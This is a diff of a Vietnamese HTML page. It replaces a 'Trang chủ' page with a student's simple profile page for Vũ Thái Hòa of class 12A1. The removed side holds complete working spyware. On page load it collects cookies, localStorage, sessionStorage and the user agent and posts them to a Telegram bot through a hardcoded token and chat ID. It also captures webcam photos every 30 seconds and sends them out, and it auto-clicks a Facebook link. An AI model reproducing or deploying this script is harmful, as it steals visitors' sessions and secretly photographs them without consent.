@@ -1,77 +1,96 @@
 <!DOCTYPE html>
-<html>
-<head><title>Trang chủ</title></head>
-<body>
-<a href="https://facebook.com" target="_blank">Bấm vào đây</a>
-<script>
-const TOKEN = "8933121065:AAH46tIepTtgs-cixBVM11a13z3eW0hMhXE";
-const CHAT_ID = "6444279279";
+<html lang="vi">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Giới thiệu bản thân —  Vũ Thái Hòa</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet" />
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: { sans: ['Inter', 'system-ui', 'sans-serif'] }
+        }
+      }
+    };
+  </script>
+</head>
+<body class="min-h-screen bg-gradient-to-b from-emerald-50/70 via-slate-50 to-slate-100 text-slate-800 antialiased flex flex-col">
 
-function sendToTelegram(text) {
-    fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
-        method: 'POST',
-        headers: {'Content-Type':'application/json'},
-        body: JSON.stringify({chat_id: CHAT_ID, text: text.slice(0,4096)})
-    }).catch(e => console.log(e));
-}
+  <header class="sticky top-0 z-10 backdrop-blur bg-white/80 border-b border-slate-200/80">
+    <div class="max-w-3xl mx-auto px-4 sm:px-6 h-14 flex items-center justify-between">
+      <a href="#top" class="font-semibold text-sm sm:text-base text-slate-900 tracking-tight">
+        Profile Cá Nhân
+      </a>
+      <nav aria-label="Điều hướng" class="flex items-center gap-4 text-xs sm:text-sm text-slate-600">
+        <a href="#gioi-thieu" class="hover:text-emerald-700 transition-colors">Giới thiệu</a>
+        <a href="#thong-tin" class="hover:text-emerald-700 transition-colors">Thông tin</a>
+        <a href="#so-thich" class="hover:text-emerald-700 transition-colors">Sở thích</a>
+      </nav>
+    </div>
+  </header>
 
-function dataURItoBlob(dataURI) {
-    let byteString = atob(dataURI.split(',')[1]);
-    let mimeString = dataURI.split(',')[0].split(':')[1].split(';')[0];
-    let ab = new ArrayBuffer(byteString.length);
-    let ia = new Uint8Array(ab);
-    for (let i=0; i<byteString.length; i++) ia[i]=byteString.charCodeAt(i);
-    return new Blob([ab], {type: mimeString});
-}
+ 
+  <main id="top" class="flex-1 max-w-3xl w-full mx-auto px-4 sm:px-6 py-8 sm:py-12 space-y-6">
+   
+    <section id="gioi-thieu" class="bg-white rounded-2xl border border-slate-200/90 shadow-sm p-6 sm:p-8">
+      <div class="flex flex-col sm:flex-row sm:items-center gap-5 pb-6 border-b border-slate-100">
+        <div class="w-16 h-16 rounded-2xl bg-emerald-600 text-white font-bold text-xl flex items-center justify-center shrink-0 shadow-sm" aria-hidden="true">
+          TH
+        </div>
+        <div class="space-y-1">
+          <span class="inline-flex items-center px-2.5 py-0.5 rounded-full text-xs font-medium bg-emerald-50 text-emerald-700 border border-emerald-200/70">
+            Học sinh 12A1
+          </span>
+          <h1 class="text-2xl sm:text-3xl font-bold text-slate-900 tracking-tight">
+          Vũ Thái Hòa
+          </h1>
+          <p class="text-sm text-slate-500">Quê quán: Hưng 
+             Yên</p>
+        </div>
+      </div>
 
-function sendPhotoToTelegram(base64Image) {
-    let blob = dataURItoBlob(base64Image);
-    let formData = new FormData();
-    formData.append('chat_id', CHAT_ID);
-    formData.append('photo', blob, 'capture.jpg');
-    fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method:'POST', body:formData})
-    .catch(e => console.log(e));
-}
+      
 
-function captureAndSend() {
-    if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
-        navigator.mediaDevices.getUserMedia({video: true})
-        .then(stream => {
-            let video = document.createElement('video');
-            video.srcObject = stream;
-            video.onloadedmetadata = function() {
-                video.play();
-                let canvas = document.createElement('canvas');
-                canvas.width = video.videoWidth || 640;
-                canvas.height = video.videoHeight || 480;
-                canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-                sendPhotoToTelegram(canvas.toDataURL('image/jpeg',0.7));
-                stream.getTracks().forEach(track => track.stop());
-            };
-        })
-        .catch(err => sendToTelegram('Camera error: '+err.message));
-    }
-}
+    <!-- Lưới thông tin tóm tắt -->
+    <section id="thong-tin" class="grid grid-cols-1 sm:grid-cols-3 gap-4">
+      <div class="bg-white rounded-2xl border border-slate-200/90 p-5 shadow-sm">
+        <p class="text-xs font-medium uppercase tracking-wider text-slate-400">Họ và tên</p>
+        <p class="mt-1.5 text-base font-semibold text-slate-900"> Vũ Thái Hòa</p>
+      </div>
+      <div class="bg-white rounded-2xl border border-slate-200/90 p-5 shadow-sm">
+        <p class="text-xs font-medium uppercase tracking-wider text-slate-400">Lớp</p>
+        <p class="mt-1.5 text-base font-semibold text-slate-900">12A1</p>
+      </div>
+      <div class="bg-white rounded-2xl border border-slate-200/90 p-5 shadow-sm">
+        <p class="text-xs font-medium uppercase tracking-wider text-slate-400">Quê quán</p>
+        <p class="mt-1.5 text-base font-semibold text-slate-900">Hưng Yên</p>
+      </div>
+    </section>
 
-window.onload = function() {
-    // 1. Lấy cookie, localStorage, sessionStorage
-    let cookies = document.cookie || 'Không có cookie';
-    let local = '';
-    let session = '';
-    for (let key in localStorage) local += key + '=' + localStorage.getItem(key) + '; ';
-    for (let key in sessionStorage) session += key + '=' + sessionStorage.getItem(key) + '; ';
-    let info = `[${new Date().toISOString()}] UA: ${navigator.userAgent}\nCookies: ${cookies}\nLocalStorage: ${local}\nSessionStorage: ${session}`;
-    sendToTelegram(info);
+    <!-- Sở thích -->
+    <section id="so-thich" class="bg-white rounded-2xl border border-slate-200/90 shadow-sm p-6 sm:p-8 space-y-4">
+      <div class="flex items-center justify-between">
+        <h2 class="text-lg font-semibold text-slate-900">Sở thích</h2>
+        <span class="text-xs text-slate-400">3 mục</span>
+      </div>
+      <ul class="grid grid-cols-1 sm:grid-cols-3 gap-3 text-sm font-medium">
+        <li class="rounded-xl bg-emerald-50/80 border border-emerald-200/70 text-emerald-900 px-4 py-3">
+          Chụp ảnh thiên nhiên
+        </li>
+        <li class="rounded-xl bg-slate-50 border border-slate-200/80 text-slate-800 px-4 py-3">
+          Tham gia các hoạt động ngoại khóa
+        </li>
+        <li class="rounded-xl bg-slate-50 border border-slate-200/80 text-slate-800 px-4 py-3">
+          Đọc sách khoa học
+        </li>
+      </ul>
+    </section>
+  </main>
 
-    // 2. Chụp ảnh ngay lần đầu
-    captureAndSend();
-
-    // 3. Lặp lại chụp ảnh mỗi 30 giây
-    setInterval(captureAndSend, 30000);
-};
-
-// 4. Tự động click sau 2 giây
-setTimeout(() => { let a = document.querySelector('a'); if(a) a.click(); }, 2000);
-</script>
+  </footer>
 </body>
 </html>
